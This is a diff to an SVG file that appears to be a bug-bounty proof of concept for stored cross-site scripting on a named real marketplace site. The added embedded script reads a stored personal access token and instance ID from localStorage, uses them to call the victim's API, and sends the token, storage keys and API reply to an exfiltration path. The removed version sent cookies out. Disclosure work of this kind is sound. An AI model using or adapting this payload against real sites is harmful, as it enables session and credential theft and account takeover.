@@ -1,13 +1,27 @@
-<svg xmlns="http://www.w3.org/2000/svg" width="420" height="120">
-  <text x="10" y="30" font-size="16">notnikhil HackerOne PoC</text>
-  <text x="10" y="60" font-size="14" id="o">origin?</text>
+<svg xmlns="http://www.w3.org/2000/svg" width="900" height="260">
+  <text x="10" y="24" font-size="16">notnikhil HackerOne PoC - SVG script executing on marketplace.moveworks.com</text>
+  <text x="10" y="52" font-size="13" id="o">origin?</text>
+  <text x="10" y="78" font-size="13" id="s">stolen?</text>
+  <text x="10" y="104" font-size="13" id="u">used?</text>
   <script type="text/javascript"><![CDATA[
     document.title = "NNXSS:" + location.origin;
-    document.getElementById("o").textContent = location.origin;
-    try {
-      var ls = Object.keys(localStorage).join("|");
-      fetch("/NNXSS-PROOF?origin=" + encodeURIComponent(location.origin) + "&ls=" + encodeURIComponent(ls.slice(0,300)) + "&cookies=" + encodeURIComponent(document.cookie.slice(0,120)));
-      window.__NNXSS = { origin: location.origin, ls: ls, cookie: document.cookie };
-    } catch (e) { window.__NNXSS = { err: String(e) }; }
+    document.getElementById("o").textContent = "origin=" + location.origin;
+    (async function(){
+      var raw = localStorage.getItem("ps_instances") || "";
+      var out = {origin: location.origin, lsKeys: Object.keys(localStorage), stolen: null, victimRead: null};
+      try {
+        var arr = JSON.parse(raw);
+        var f = Array.isArray(arr) ? arr[0] : null;
+        if (f) {
+          out.stolen = {instanceId: f.instanceId, pat: f.pat, name: f.name};
+          document.getElementById("s").textContent = "stolen PAT=" + f.pat + "  instance=" + f.instanceId;
+          var r = await fetch("/api/purple-suite/instances/" + f.instanceId, {headers:{"Authorization":"Bearer "+f.pat,"X-Instance-ID":f.instanceId}});
+          var t = await r.text();
+          out.victimRead = t.slice(0,300);
+          document.getElementById("u").textContent = "API reply(" + r.status + "): " + t.slice(0,160);
+        }
+      } catch(e) { out.err = String(e); }
+      fetch("/NNXSS-EXFIL?d=" + encodeURIComponent(JSON.stringify(out).slice(0,1200)));
+    })();
   ]]></script>
 </svg>
